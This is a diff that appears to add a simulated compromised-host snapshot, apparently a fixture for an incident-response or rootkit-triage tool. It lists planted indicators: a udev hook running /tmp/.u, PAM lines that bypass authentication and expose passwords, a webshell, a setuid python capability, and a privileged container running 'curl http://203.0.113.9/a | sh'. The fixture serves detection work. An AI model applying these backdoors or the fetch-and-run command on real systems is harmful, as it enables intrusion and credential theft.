@@ -262,4 +262,67 @@ ExecStart={ path=/usr/bin/node ; argv[]=/usr/bin/node /srv/shopbot/index.js ; ig
 @@@ top
   812 root      0.3 nginx    nginx: master process /usr/sbin/nginx
     1 root      0.0 systemd  /sbin/init
+@@@ caps
+/usr/bin/ping cap_net_raw=ep
+/usr/bin/python3.12 cap_setuid=ep
+@@@ sshdconf
+permitemptypasswords no
+authorizedkeyscommand none
+trustedusercakeys none
+authorizedkeysfile .ssh/authorized_keys .ssh/authorized_keys2
+@@@ unowned
+/usr/bin/coolify-helper
+/etc/update-motd.d/99-hoster
+@@@ shadowed
+/root/.local/bin/top
+@@@ hooks
+@@f /etc/udev/rules.d/99-net.rules
+SUBSYSTEM=="net", RUN+="/bin/sh -c '/tmp/.u'"
+@@@ userunits
+/home/deploy/.config/systemd/user/.dnsupdate.service	/home/deploy/.x/dnser
+@@@ procs2
+4120	www-data	kworker/0:1	/usr/bin/perl	kthread		[kworker/0:1]
+@@@ procmounts
+@@@ hidproc
+@@@ kmods
+@@taint 4096
+ext4	listed	
+nvidia	listed	POE
+@@@ ksyms
+@@@ ioc
+/root/.config/cron/perfcc
+@@@ tmpexec
+elf	/dev/shm/.k/run
+@@@ devfiles
+@@@ oddnames
+@@@ hidbin
+@@@ attrs
+----i---------e------- /root/.ssh/authorized_keys
+@@@ webshell
+shell	/var/www/html/wp-content/uploads/2026/11/img.php
+@@@ pam
+/etc/pam.d/common-auth:auth	required			pam_permit.so
+/etc/pam.d/sshd:auth optional pam_exec.so quiet expose_authtok /usr/lib/.a
+@@@ sudorules
+/etc/sudoers.d/90-cloud-init-users:deploy ALL=(ALL) NOPASSWD:ALL
+@@@ shadowst
+root:locked
+www-data:locked
+deploy:set
+@@@ hosts
+127.0.0.1 localhost
+@@@ listen
+LISTEN 0 511 0.0.0.0:80 0.0.0.0:* users:(("nginx",pid=812,fd=6))
+@@@ conns
+0 0 203.0.113.10:51112 45.155.205.233:443 users:(("bash",pid=4133,fd=0))
+0 0 203.0.113.10:22 203.0.113.7:51234 users:(("sshd",pid=900,fd=4))
+@@@ rawsock
+@@@ nat
+@@@ containers
+@@ok
+/coolify-proxy	traefik:v3.1	false		/var/run/docker.sock:false,	["/entrypoint.sh"] null
+/sys-helper	alpine:latest	true	host	/:true,	null ["sh","-c","curl http://203.0.113.9/a | sh"]
+@@@ logstate
+null	/root/.bash_history
+@@@ history
 `
